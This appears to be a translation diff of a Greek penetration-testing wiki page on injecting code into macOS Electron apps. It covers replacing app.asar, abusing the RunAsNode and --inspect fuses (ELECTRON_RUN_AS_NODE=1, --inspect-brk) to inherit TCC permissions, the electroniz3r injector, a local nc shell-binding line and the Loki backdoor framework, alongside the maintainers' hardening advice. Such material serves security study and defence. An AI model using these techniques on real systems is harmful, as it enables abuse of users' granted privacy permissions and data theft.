-Διορθωμένες εκδόσεις Electron: **22.3.24**, **24.8.3**, **25.8.1**, **26.2.1** και **27.0.0-alpha.7**. Οι επιτιθέμενοι που εντοπίζουν μια εφαρμογή η οποία εκτελεί παλαιότερη έκδοση μπορούν να αντικαταστήσουν το `Contents/Resources/app.asar` με δικό τους κατάλογο, ώστε να εκτελέσουν κώδικα με τα TCC entitlements της εφαρμογής.<sup>[[3]](#references)</sup> 
+Διορθωμένες εκδόσεις του Electron: **22.3.24**, **24.8.3**, **25.8.1**, **26.2.1** και **27.0.0-alpha.7**. Οι εισβολείς που εντοπίζουν μια εφαρμογή η οποία εκτελεί παλαιότερη έκδοση μπορούν να αντικαταστήσουν το `Contents/Resources/app.asar` με δικό τους κατάλογο, ώστε να εκτελέσουν κώδικα με τα δικαιώματα TCC της εφαρμογής.<sup>[[3]](#references)</sup> 
 
-### Συμπλέγμα CVE του 2024 για τα “RunAsNode” / “enableNodeCliInspectArguments”
+### <span class="translation-source-anchor" id="2024-runasnode--enablenodecliinspectarguments-cve-cluster"></span>Σύμπλεγμα CVE του 2024 για τα “RunAsNode” / “enableNodeCliInspectArguments”
 
-Τον Ιανουάριο του 2024, μια σειρά από CVE (CVE-2024-23738 έως CVE-2024-23743) ανέδειξε ότι πολλές εφαρμογές Electron διανέμονται με ενεργοποιημένα τα fuses **RunAsNode** και **EnableNodeCliInspectArguments**. Έτσι, ένας τοπικός επιτιθέμενος μπορεί να επανεκκινήσει το πρόγραμμα με τη μεταβλητή περιβάλλοντος `ELECTRON_RUN_AS_NODE=1` ή με flags όπως το `--inspect-brk`, μετατρέποντάς το σε μια *γενική* διεργασία Node.js που κληρονομεί όλα τα sandbox και TCC permissions της εφαρμογής.<sup>[[4]](#references)</sup>
+Τον Ιανουάριο του 2024, μια σειρά CVE (CVE-2024-23738 έως CVE-2024-23743) ανέδειξε ότι πολλές εφαρμογές Electron διατίθενται με τις ασφάλειες **RunAsNode** και **EnableNodeCliInspectArguments** ακόμη ενεργοποιημένες. Επομένως, ένας τοπικός εισβολέας μπορεί να επανεκκινήσει το πρόγραμμα με τη μεταβλητή περιβάλλοντος `ELECTRON_RUN_AS_NODE=1` ή με σημαίες όπως `--inspect-brk`, μετατρέποντάς το σε μια *γενικού σκοπού* διεργασία Node.js και κληρονομώντας όλα τα δικαιώματα sandbox και TCC της εφαρμογής.<sup>[[4]](#references)</sup>
 
-Παρότι η ομάδα Electron αμφισβήτησε τη βαθμολογία «critical» και επισήμανε ότι ο επιτιθέμενος χρειάζεται ήδη δυνατότητα τοπικής εκτέλεσης κώδικα, το ζήτημα παραμένει χρήσιμο κατά το post-exploitation, επειδή μετατρέπει κάθε ευάλωτο Electron bundle σε ένα binary *living-off-the-land* που μπορεί, για παράδειγμα, να διαβάσει Contacts, Photos ή άλλους ευαίσθητους πόρους για τους οποίους είχε προηγουμένως δοθεί άδεια στην desktop app.<sup>[[4]](#references)</sup>
+Παρότι η ομάδα του Electron αμφισβήτησε τη βαθμολογία «κρίσιμη» και επισήμανε ότι ο εισβολέας χρειάζεται ήδη τη δυνατότητα εκτέλεσης κώδικα τοπικά, το ζήτημα παραμένει χρήσιμο μετά την εκμετάλλευση, επειδή μετατρέπει κάθε ευάλωτο πακέτο Electron σε ένα δυαδικό αρχείο *που αξιοποιεί τα διαθέσιμα εργαλεία του συστήματος* , το οποίο μπορεί, για παράδειγμα, να διαβάσει τις επαφές, τις φωτογραφίες ή άλλους ευαίσθητους πόρους στους οποίους είχε προηγουμένως παραχωρηθεί πρόσβαση στην εφαρμογή επιφάνειας εργασίας.<sup>[[4]](#references)</sup>
 
-Οδηγίες άμυνας από τους maintainers του Electron:<sup>[[4]](#references)</sup>
+Οδηγίες άμυνας από τους συντηρητές του Electron:<sup>[[4]](#references)</sup>
 
-* Απενεργοποιήστε τα fuses `RunAsNode` και `EnableNodeCliInspectArguments` στα production builds.
-* Χρησιμοποιήστε το νεότερο API **UtilityProcess** αν η εφαρμογή σας χρειάζεται νόμιμα μια βοηθητική διεργασία Node.js, αντί να ενεργοποιήσετε ξανά αυτά τα fuses. 
+* Απενεργοποιήστε τις ασφάλειες `RunAsNode` και `EnableNodeCliInspectArguments` στις εκδόσεις παραγωγής.
+* Χρησιμοποιήστε το νεότερο API **UtilityProcess** , αν η εφαρμογή σας χρειάζεται νόμιμα μια βοηθητική διεργασία Node.js, αντί να ενεργοποιήσετε ξανά αυτές τις ασφάλειες. 
 
-## Αυτόματο Injection
+## <span class="translation-source-anchor" id="automatic-injection"></span>Αυτόματη έγχυση
 
 - [**electroniz3r**](https://github.com/r3ggi/electroniz3r)
 
-Το εργαλείο [**electroniz3r**](https://github.com/r3ggi/electroniz3r) μπορεί να χρησιμοποιηθεί εύκολα για να **εντοπίσει ευάλωτες εφαρμογές electron** που είναι εγκατεστημένες και να κάνει inject κώδικα σε αυτές. Το εργαλείο θα προσπαθήσει να χρησιμοποιήσει την τεχνική **`--inspect`**:<sup>[[5]](#references)</sup>
+Το εργαλείο [**electroniz3r**](https://github.com/r3ggi/electroniz3r) μπορεί εύκολα να χρησιμοποιηθεί για να **εντοπίσει ευάλωτες εφαρμογές Electron** που είναι εγκατεστημένες και να εισαγάγει κώδικα σε αυτές. Αυτό το εργαλείο θα προσπαθήσει να χρησιμοποιήσει την τεχνική **`--inspect`** :<sup>[[5]](#references)</sup>
 
-Πρέπει να το κάνετε compile μόνοι σας και μπορείτε να το χρησιμοποιήσετε ως εξής:
+Πρέπει να το μεταγλωττίσετε μόνοι σας και μπορείτε να το χρησιμοποιήσετε ως εξής:
 
 ```bash
 # Find electron apps
@@ -496,19 +496,19 @@ Shell binding requested. Check `nc 127.0.0.1 12345`
 
 - [https://github.com/boku7/Loki](https://github.com/boku7/Loki)
 
-Το Loki σχεδιάστηκε για να εγκαθιστά backdoor σε εφαρμογές Electron, αντικαθιστώντας τα αρχεία JavaScript των εφαρμογών με τα αρχεία JavaScript του Loki Command & Control.
+Το Loki σχεδιάστηκε για να εγκαθιστά κερκόπορτα σε εφαρμογές Electron, αντικαθιστώντας τα αρχεία JavaScript των εφαρμογών με τα αρχεία JavaScript Command & Control του Loki.
 
 ## <span class="translation-source-anchor" id="references"></span>Πηγές
 
-- [1] [Electron Fuses](https://www.electronjs.org/docs/latest/tutorial/fuses)
-- [2] [Εγχυση στο macOS μέσω frameworks τρίτων - TrustedSec](https://www.trustedsec.com/blog/macos-injection-via-third-party-frameworks)
-- [3] [Παράκαμψη της ακεραιότητας του ASAR μέσω σύγχυσης τύπου αρχείου (GHSA-7m48-wc93-9g85)](https://github.com/electron/electron/security/advisories/GHSA-7m48-wc93-9g85)
-- [4] [Δήλωση σχετικά με τα CVE του 'runAsNode' - Electron](https://www.electronjs.org/blog/statement-run-as-node-cves)
-- [5] [DEF CON 31 - ELECTRONizing την ιδιωτικότητα στο macOS - Ένα νέο όπλο στο οπλοστάσιο του Red Teaming - Wojciech Reguła](https://m.youtube.com/watch?v=VWQY5R2A6X8)
+- [1] [Ηλεκτρονικές ασφάλειες](https://www.electronjs.org/docs/latest/tutorial/fuses)
+- [2] [Εισαγωγή κώδικα σε macOS μέσω πλαισίων τρίτων - TrustedSec](https://www.trustedsec.com/blog/macos-injection-via-third-party-frameworks)
+- [3] [Παράκαμψη της ακεραιότητας ASAR μέσω σύγχυσης τύπου αρχείου (GHSA-7m48-wc93-9g85)](https://github.com/electron/electron/security/advisories/GHSA-7m48-wc93-9g85)
+- [4] [Δήλωση σχετικά με τα CVE του «runAsNode» - Electron](https://www.electronjs.org/blog/statement-run-as-node-cves)
+- [5] [DEF CON 31 - Αξιοποίηση του Electron στο macOS για την προστασία της ιδιωτικότητας – Ένα νέο όπλο στο οπλοστάσιο της ομάδας Red Team - Wojciech Reguła](https://m.youtube.com/watch?v=VWQY5R2A6X8)
 - [6] [Μεταβλητές περιβάλλοντος | Electron](https://www.electronjs.org/docs/latest/api/environment-variables#electron_run_as_node)
-- [7] [Γιατί οι εφαρμογές Electron δεν μπορούν να αποθηκεύουν τα μυστικά σας εμπιστευτικά: επιλογή --inspect](https://medium.com/@metnew/why-electron-apps-cant-store-your-secrets-confidentially-inspect-option-a49950d6d51f)
-- [8] [Αναφορά HackerOne #1274695 - Κατάχρηση του debugging του Electron για τη λήψη αυθαίρετων αρχείων](https://hackerone.com/reports/1274695)
-- [9] [Χέρι στο βάζο με τα cookies: Εξαγωγή cookies με τη θύρα Remote Debugger του Chromium - SpecterOps](https://posts.specterops.io/hands-in-the-cookie-jar-dumping-cookies-with-chromiums-remote-debugger-port-34c4f468844e)
-- [10] [Αντιμετώπιση προβλημάτων αποτυχίας εξαγωγής cookies με το Remote Debugger του Chromium - slyd0g](https://slyd0g.medium.com/debugging-cookie-dumping-failures-with-chromiums-remote-debugger-8a4c4d19429f)
+- [7] [Γιατί οι εφαρμογές Electron δεν μπορούν να αποθηκεύσουν τα μυστικά σας με εμπιστευτικότητα: επιλογή --inspect](https://medium.com/@metnew/why-electron-apps-cant-store-your-secrets-confidentially-inspect-option-a49950d6d51f)
+- [8] [Αναφορά HackerOne #1274695 - Κατάχρηση του εντοπισμού σφαλμάτων του Electron για τη λήψη αυθαίρετων αρχείων](https://hackerone.com/reports/1274695)
+- [9] [Χέρι στο βάζο με τα μπισκότα: Εξαγωγή cookies με τη θύρα απομακρυσμένου εντοπισμού σφαλμάτων του Chromium - SpecterOps](https://posts.specterops.io/hands-in-the-cookie-jar-dumping-cookies-with-chromiums-remote-debugger-port-34c4f468844e)
+- [10] [Αντιμετώπιση προβλημάτων αποτυχίας εξαγωγής cookies με τον απομακρυσμένο εντοπισμό σφαλμάτων του Chromium - slyd0g](https://slyd0g.medium.com/debugging-cookie-dumping-failures-with-chromiums-remote-debugger-8a4c4d19429f)
 
 {{#include ../../../banners/hacktricks-training.md}}
